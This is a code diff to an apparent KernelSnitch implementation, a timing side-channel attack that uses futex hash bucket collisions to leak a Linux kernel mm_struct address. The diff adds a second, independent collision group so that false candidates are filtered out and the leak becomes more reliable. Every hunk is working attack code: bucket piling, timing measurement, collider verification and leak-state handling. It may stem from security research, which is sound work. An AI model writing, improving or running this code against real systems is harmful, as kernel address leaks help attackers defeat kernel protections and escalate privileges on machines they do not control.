@@ -88,6 +88,9 @@ namespace ghostlock::kernelsnitch {
         volatile size_t verbose;
 
         size_t collisions;
+        /* Second, independent collision group (a different futex bucket);
+         * collisions_b = 0 disables the extra check. */
+        size_t collisions_b;
         /* mm object stride (profile); 0 disables the geometry filter. */
         size_t object_stride;
         size_t thread_cnt;
@@ -100,6 +103,7 @@ namespace ghostlock::kernelsnitch {
         volatile unsigned char inc_futex[PAGE_SIZE];
 
         volatile size_t *futex_addrs;
+        volatile size_t *futex_addrs_b;
         volatile size_t *times;
         volatile size_t found;
         volatile size_t mm_struct;
@@ -247,6 +251,11 @@ namespace ghostlock::kernelsnitch {
         for (size_t i = 1; i < ks->collisions; ++i) {
             if (futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[0], candidate) !=
                 futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[i], candidate))
+                return 0;
+        }
+        for (size_t i = 1; i < ks->collisions_b; ++i) {
+            if (futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs_b[0], candidate) !=
+                futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs_b[i], candidate))
                 return 0;
         }
         return 1;
@@ -456,6 +465,10 @@ namespace ghostlock::kernelsnitch {
         ks->futex_addrs = static_cast<volatile size_t *>(SYSCHK(mmap(0, sizeof(size_t) * (ks->collisions + 1),
                                                                      PROT_WRITE | PROT_READ,
                                                                      MAP_ANON | MAP_SHARED, -1, 0)));
+        ks->collisions_b = 0;
+        ks->futex_addrs_b = static_cast<volatile size_t *>(SYSCHK(mmap(
+            0, sizeof(size_t) * (__collision_cnt + 1), PROT_WRITE | PROT_READ,
+            MAP_ANON | MAP_SHARED, -1, 0)));
 
         if (ks->verbose)
             pr_info(
@@ -478,6 +491,10 @@ namespace ghostlock::kernelsnitch {
 #endif
 #ifndef KERNELSNITCH_COLLISION_POOL
 #define KERNELSNITCH_COLLISION_POOL 64
+#endif
+/* Addresses in the second, independent collision group (wanted = this - 1). */
+#ifndef KERNELSNITCH_SECOND_COLLISIONS
+#define KERNELSNITCH_SECOND_COLLISIONS 4
 #endif
 #ifndef KERNELSNITCH_EARLY_PROBE_MIN_EXTRA
 #define KERNELSNITCH_EARLY_PROBE_MIN_EXTRA 4
@@ -524,7 +541,7 @@ namespace ghostlock::kernelsnitch {
 
     static size_t __prove_collision_pool(struct kernelsnitch_shared_state *ks, coll_cand_t *verified, size_t n_verified,
                                          size_t verify_approx_time, size_t verify_repeat, size_t verify_avg, size_t id,
-                                         int32_t drain_on_short) {
+                                         volatile size_t *dest, int32_t drain_on_short) {
         size_t wanted = ks->collisions - 1;
         /* pass 1 drains the pile.
        Piled-bucket colliders collapse while ambient buckets stay slow. */
@@ -553,7 +570,7 @@ namespace ghostlock::kernelsnitch {
         for (size_t j = 0; j < n_alive && count < wanted; ++j) {
             size_t t3 = __measure(alive[j], verify_repeat, verify_avg);
             if (t3 > verify_approx_time * KERNELSNITCH_THRESHOLD_MULT) {
-                ks->futex_addrs[++count] = alive[j];
+                dest[++count] = alive[j];
                 if (ks->verbose) pr_info("  collider %016zx t=%zu repiled=%zu\n", alive[j], alive_t[j], t3);
             } else if (ks->verbose) {
                 pr_info("  reject   %016zx t=%zu repiled=%zu\n", alive[j], alive_t[j], t3);
@@ -570,32 +587,33 @@ namespace ghostlock::kernelsnitch {
 
     static size_t __verify_collision_pool(struct kernelsnitch_shared_state *ks, coll_cand_t *best,
                                           size_t verify_approx_time, size_t verify_repeat, size_t verify_avg,
-                                          size_t verify_limit, size_t id, int32_t drain_on_short) {
+                                          size_t verify_limit, size_t id, volatile size_t *dest,
+                                          int32_t drain_on_short) {
         coll_cand_t verified[KERNELSNITCH_COLLISION_POOL];
         size_t n_verified = __screen_collision_pool(ks, best, verify_approx_time, verify_repeat, verify_avg,
                                                     verify_limit,
                                                     verified);
         return __prove_collision_pool(ks, verified, n_verified, verify_approx_time, verify_repeat, verify_avg, id,
-                                      drain_on_short);
+                                      dest, drain_on_short);
     }
 
     /* One full scan pass returns confirmed colliders, excluding the target */
     static size_t __collision_pass(struct kernelsnitch_shared_state *ks, size_t scan_repeat, size_t scan_avg,
-                                   size_t verify_repeat, size_t verify_avg) {
-#define ID 128
-        size_t wanted = ks->collisions - 1;
+                                   size_t verify_repeat, size_t verify_avg, size_t target_id,
+                                   size_t case_wanted, volatile size_t *dest) {
+        size_t wanted = case_wanted;
         size_t scan_approx_time = std::min(__measure((size_t) &ks->futexes[0], scan_repeat, scan_avg),
                                            __measure((size_t) &ks->futexes[4096 + 8], scan_repeat, scan_avg));
         size_t verify_approx_time = std::min(__measure((size_t) &ks->futexes[0], verify_repeat, verify_avg),
                                              __measure((size_t) &ks->futexes[4096 + 8], verify_repeat, verify_avg));
 
-        /* piled-up hash bucket ID 128 */
-        __increase(ks, ID, APPENDED_FUTEXES);
+        /* pile up the target bucket */
+        __increase(ks, target_id, APPENDED_FUTEXES);
         if (ks->verbose)
             pr_info("pass scan=%zu/%zu verify=%zu/%zu\n", scan_repeat, scan_avg, verify_repeat,
                     verify_avg);
 
-        ks->futex_addrs[0] = (size_t) &ks->inc_futex[ID];
+        dest[0] = (size_t) &ks->inc_futex[target_id];
         if (ks->verbose) pr_info("target    %016zx\n", ks->futex_addrs[0]);
         /* pool of slow candidates, verified below */
         auto *best = static_cast<coll_cand_t *>(
@@ -644,7 +662,7 @@ namespace ghostlock::kernelsnitch {
                 if (screened >= wanted) {
                     size_t count = __prove_collision_pool(ks, cheap_verified, screened, verify_approx_time,
                                                           verify_repeat,
-                                                          verify_avg, ID, 0);
+                                                          verify_avg, target_id, dest, 0);
                     if (count == wanted) {
                         free(best);
                         return count;
@@ -658,7 +676,7 @@ namespace ghostlock::kernelsnitch {
                 full_probed = 1;
                 if (ks->verbose) pr_info("early verifying at scan %zu/%zu\n", i, ks->total_futexes);
                 size_t count = __verify_collision_pool(ks, best, verify_approx_time, verify_repeat, verify_avg,
-                                                       KERNELSNITCH_COLLISION_POOL, ID, 0);
+                                                       KERNELSNITCH_COLLISION_POOL, target_id, dest, 0);
                 if (count == wanted) {
                     free(best);
                     return count;
@@ -669,10 +687,9 @@ namespace ghostlock::kernelsnitch {
             }
         }
         size_t count = __verify_collision_pool(ks, best, verify_approx_time, verify_repeat, verify_avg,
-                                               KERNELSNITCH_COLLISION_POOL, ID, 1);
+                                               KERNELSNITCH_COLLISION_POOL, target_id, dest, 1);
         free(best);
         return count;
-#undef ID
     }
 
     /**
@@ -688,18 +705,39 @@ namespace ghostlock::kernelsnitch {
 
         size_t wanted = ks->collisions - 1;
         size_t count = __collision_pass(ks, MEASURE_FAST_REPEAT, MEASURE_FAST_AVG, MEASURE_SLOW_REPEAT,
-                                        MEASURE_SLOW_AVG);
+                                        MEASURE_SLOW_AVG, 128, wanted, ks->futex_addrs);
         if (count < wanted) {
             pr_warning("fast pass found %zu/%zu collisions; retrying conservative\n", count, wanted);
-            count = __collision_pass(ks, MEASURE_SLOW_REPEAT, MEASURE_SLOW_AVG, MEASURE_SLOW_REPEAT, MEASURE_SLOW_AVG);
+            count = __collision_pass(ks, MEASURE_SLOW_REPEAT, MEASURE_SLOW_AVG, MEASURE_SLOW_REPEAT,
+                                     MEASURE_SLOW_AVG, 128, wanted, ks->futex_addrs);
         }
-        if (wanted == count) {
-            if (ks->verbose) pr_info("found %zu collisions\n", count);
-            ks->state = KERNELSNITCH_COLLISIONS_FOUND;
-        } else {
+        if (wanted != count) {
             pr_warning("only found %zu collisions -> cannot continue\n", count);
             ks->state = KERNELSNITCH_COLLISIONS_NOT_FOUND;
+            return;
         }
+        if (ks->verbose) pr_info("found %zu collisions\n", count);
+        /* A second, independent group in a different futex bucket makes a
+         * false candidate satisfy one predicate per group; the true mm
+         * satisfies both. A short second group fails the leak (fail closed)
+         * rather than silently weakening the predicate. */
+        size_t second_wanted = KERNELSNITCH_SECOND_COLLISIONS - 1;
+        size_t count_b = 0;
+        if (second_wanted > 0) {
+            count_b = __collision_pass(ks, MEASURE_SLOW_REPEAT, MEASURE_SLOW_AVG,
+                                       MEASURE_SLOW_REPEAT, MEASURE_SLOW_AVG, 192,
+                                       second_wanted, ks->futex_addrs_b);
+        }
+        if (second_wanted > 0 && count_b < second_wanted) {
+            pr_warning("second collision group %zu/%zu -> cannot continue\n",
+                       count_b, second_wanted);
+            ks->state = KERNELSNITCH_COLLISIONS_NOT_FOUND;
+            return;
+        }
+        ks->collisions_b = second_wanted > 0 ? count_b + 1 : 0;
+        if (ks->verbose)
+            pr_info("found %zu + %zu collisions (two groups)\n", count, count_b);
+        ks->state = KERNELSNITCH_COLLISIONS_FOUND;
     }
 
     int32_t context_has_collisions(const KernelSnitchContext *ks) {
@@ -779,6 +817,8 @@ namespace ghostlock::kernelsnitch {
         ks->tids = 0;
         munmap((void *) ks->futex_addrs, sizeof(size_t) * (ks->collisions + 1));
         ks->futex_addrs = 0;
+        munmap((void *) ks->futex_addrs_b, sizeof(size_t) * (ks->collisions + 1));
+        ks->futex_addrs_b = 0;
         munmap((void *) ks->futexes, FUTEX_SZ);
         ks->futexes = 0;
         if (ks->verbose) pr_info("done\n");
